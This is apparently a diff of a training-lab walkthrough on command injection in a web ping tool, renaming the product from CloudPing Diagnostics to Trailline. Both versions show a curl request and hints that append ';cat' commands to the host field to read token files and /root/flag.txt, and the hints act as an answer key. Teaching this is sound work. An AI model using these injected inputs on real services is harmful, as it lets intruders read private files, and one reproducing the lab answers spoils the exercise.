@@ -1,4 +1,4 @@
-# CloudPing Diagnostics - Command Injection
+# Trailline - Command Injection
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `web-2-3-command-injection/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **CloudPing Diagnostics - Command Injection** in the platform
+- [ ] Launched **Trailline - Command Injection** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **40 minutes** · Difficulty: **intermediate**
@@ -21,7 +21,7 @@
 
 ## Scenario
 
-CloudPing Diagnostics offers a web-based network diagnostic tool that
+Trailline offers a web-based network diagnostic tool that
 customers use to test connectivity to their cloud infrastructure. The tool
 accepts a hostname or IP address and runs a ping test, displaying the
 results in the browser.
@@ -93,7 +93,7 @@ Expected: `1`
 **Extract token 1 via command injection**
 
 ```bash
-curl -s -X POST http://<target>/ping -d 'host=127.0.0.1;cat /opt/cloudping/config/token.txt' | grep -E '^[a-z0-9_]+$' | head -1
+curl -s -X POST http://<target>/ping -d 'host=127.0.0.1;cat /opt/trailline/config/token.txt' | grep -E '^[a-z0-9_]+$' | head -1
 ```
 
 Expected: `cmd`
@@ -136,7 +136,7 @@ Now use it to explore the filesystem and find the tokens.
 
 <details><summary>Hint 3 (unlocks after 22 minutes)</summary>
 
-Token 1: 127.0.0.1; cat /opt/cloudping/config/token.txt
+Token 1: 127.0.0.1; cat /opt/trailline/config/token.txt
 Token 2: 127.0.0.1; cat /root/flag.txt
 Assemble: OCR{token1_token2}
 
